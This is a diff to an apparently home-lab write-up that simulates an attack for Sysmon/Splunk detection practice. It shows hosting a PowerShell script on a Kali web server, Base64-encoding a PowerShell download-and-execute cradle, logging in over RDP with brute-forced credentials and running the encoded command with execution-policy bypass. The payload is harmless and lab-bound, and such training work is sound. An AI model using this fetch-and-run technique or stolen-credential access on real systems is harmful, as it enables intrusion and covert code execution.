@@ -29,10 +29,12 @@ From initial brute force attack, used the RDP access to run a Base64-encoded Pow
 * **Confirm Sysmon is sending log data to Splunk**, (check [Project Setup](../setup.md), Add-ons/Splunk Universal Forwarder)
 * **Confirm a working RDP session** to the Windows VM using the account cracked in the brute force detection
 
-<br>
+<br><br>
 
-* **Set up the "Malicious" Script**, which in this lab, will only collect harmless system information and serve it over a local server using this script in the Kali Linux Command Line:
+## Attack Simulation
 
+### Set up the "Malicious" Script:
+* This lab will only collect harmless system information and serve it over a local server using this script in the Kali Linux Command Prompt:
 ```bash
 mkdir -p ~/web && cd ~/web
 cat > update.ps1 << 'EOF'
@@ -43,7 +45,7 @@ ipconfig
 EOF
 python3 -m http.server 8080
 ```
-    * This creates a web server running on the Kali Linux VM so that the Windows VM can download the file, which is realistic to how a real attacker would host a payload 
+* This creates a web server running on the Kali Linux VM so that the Windows VM can download the file, which is realistic to how a real attacker would host a payload 
 
 | Script | What it does |
 | :--- | :--- |
@@ -56,13 +58,16 @@ python3 -m http.server 8080
 | `EOF` | Closes the `.txt` file which finishes writiing inside `updates.ps1` |
 | `python3 -m http.server 8080` | Launches a Python built-in server on TCP port 8080 to serve files over | 
 * This creates a web server running on the Kali Linux VM so that the Windows VM can download the file, which is realistic to how a real attacker would host a payload
-
-### Results:
-![Creating 'Malicious' Script](../images/make-powershell-script.png)
-
 <br>
 
-* **Encode the command** that will be ran on the target machinie, to somewhat disguise the command from first glance like a real attacker:
+**Results:**
+![Creating 'Malicious' Script](../images/make-powershell-script.png)
+* Keep this terminal open to have the web server running
+
+<br><br>
+
+### Encode the command
+ Encode the command that will be run on the victim machine to somewhat disguise the command from first glance like a real attacker:
 ```bash
 echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:8080/update.ps1')" | iconv -t UTF-16LE | base64 -w 0; echo
 ```
@@ -72,6 +77,64 @@ echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:808
 | `DownloadString('http://192.168.20.12:8080/update.ps1')` | Pulls the script (`updates.ps1`) over HTTP from the web server without without having to save it to disk |
 | `iconv -t UTF-16LE` \| `base64 -w 0` | Encodes the command with UTF-16LE, then to Base64 (to turn into ASCII text). `-w 0` disables line wrapping to make the encoded text one unbroken string |
 
+<br>
+
+**Results**:
+![Encoding 'Malicious' Command](../images\make-script-string.png)
+* There should be a long string output, which is the UTF16LE/base64 encoded command to run the script (`updates.ps1`)
+
 <br><br>
+
+### RDP into the Victim Machine
+* Use the exploited credentials to RDP into the machine in Kali Linux Command Prompt:
+```
+xfreerdp3 /v:<Victim_IP> /u:<Victim Account Name> /cert:ignore +clipboard
+```
+| Script | What it does |
+| :--- | :--- |
+|  `xfreerdp3` | RDP executable |
+| `/v:<Victim_IP>` | Defines the target machine's IP address for the RDP session |
+| `/u:<Victim Account  Name>` | Defines target's account name |
+| `/cert:ignore ` | Accepts SSL/TLS security certificate so it doesn't prompt for verification |
+| `+clipboard` | Allows for copy and paste text/files from one machine to the other |
+
+<br>
+
+**Results:**
+![RDP Command Prompt](../images\remote-desktop-to-w10vm.png)
+* Press `Enter` when prompts for `Domain:` (Not within a Domain), and for `Password:` input the user's exploited password credential (from brute force attack).
+* Opens a **remote window** with the Windows 10 VM's UI:
+![Remote Window](../images\rdp-window10-open.png)
+
+<br><br>
+
+### Open Command Prompt on Remote Window
+Open Command Prompt on the remote window Windows 10 UI, and run the script:
+```
+powershell.exe -NoProfile -ExecutionPolicy Bypass -NoExit -EncodedCommand <Encoded Base64 String>
+```
+
+| Script | What it does |
+| :--- | :--- |
+|  `powershell.exe` | Starts powershell executable within Command Prompt|
+| `-NoProfile | Faster and less alerting way to run an executable since it doesn't load regular PowerShell profile scripts and settings |
+| `ExecutionPolicy Bypass` | Bypasses PowerShell's execution policy **only for this one script** (Does **not** turn the policy off) |
+| `-EncodedCommand` | In order to run the Base64 encoded command instead of running the normal plain text command
+* Should run the `updates.ps1` script, which would output the account username, the computer's name, and network information (IPs, subnets, gateways) of the victim's machine.
+
+<br>
+
+**Results:**
+![Remote Window Command Prompt Executable](../images\cmdline-final-attack.png)
+* Displays the computer name: `DESKTOP-JME75AT
+* Displays Account Username: `test`
+* Displays Network Configuration:
+    * IPv6 Address: `fe80::23d:be12:f89f:4a47%4`
+    * IPv4 Address: `192.168.20.13`
+    * Subnet Mask: `255.255.255.0`
+    * Default Gateway: `None`
+
+
+
 
 
